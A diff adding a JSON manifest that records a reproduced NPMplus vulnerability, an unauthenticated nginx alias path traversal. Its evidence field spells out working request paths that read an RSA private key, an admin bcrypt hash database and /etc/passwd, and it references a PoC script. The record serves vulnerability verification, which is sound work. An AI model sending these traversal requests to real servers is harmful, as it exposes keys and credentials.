@@ -1,0 +1,28 @@
+{
+  "schema": 1,
+  "software": "NPMplus",
+  "version": "2026-07-15-r1",
+  "image": {
+    "tag": "npmplus:2026-07-15-r1",
+    "digest": "sha256:f9994bab7b16968591a7edb54f45e2d8470bb9f352798948879a6e934d2e3e38",
+    "role": "repro",
+    "tar_sha256": "5e683842dc4cc9a73a95d483938aa0667d2dadd4be283f32fe3a888e8058ab9c",
+    "tar_bytes": 239674880
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-102738",
+      "verdict": "PASS",
+      "evidence": "unauthenticated GET /images/gravatar../keys.json -> HTTP 200 RSA private key PEM (keys.json, 2220B) and /images/gravatar../database.sqlite -> HTTP 200 SQLite DB (110592B, admin@example.org + $2b$13$ bcrypt hash); controls: /images/gravatar/ -> HTTP 403, /keys.json -> HTTP 200 SPA HTML only, /images/gravatar/../keys.json -> HTTP 200; /images/gravatar../../etc/passwd -> HTTP 200",
+      "verified_on": "sha256:f9994bab7b16968591a7edb54f45e2d8470bb9f352798948879a6e934d2e3e38",
+      "verified_at": "2026-12-23T16:08:51Z",
+      "nonce": "RV-d4c766c53fd87e0600c318ca",
+      "poc": "poc/cve-2026-102738.py",
+      "pcap": "evidence/CVE-2026-102738.pcap",
+      "pcap_sha256": "3bbae46c74cc82025d787f11e43865cf540f1171e7182131f62c80ebfe060532",
+      "pcap_packets": 126,
+      "title": "CVE-2026-102738 —— NPMplus 2026-07-15-r1 nginx `alias` 少斜杠路径穿越（未认证任意文件读取）（复现报告）",
+      "report": "REPORT-CVE-2026-102738.md"
+    }
+  ]
+}
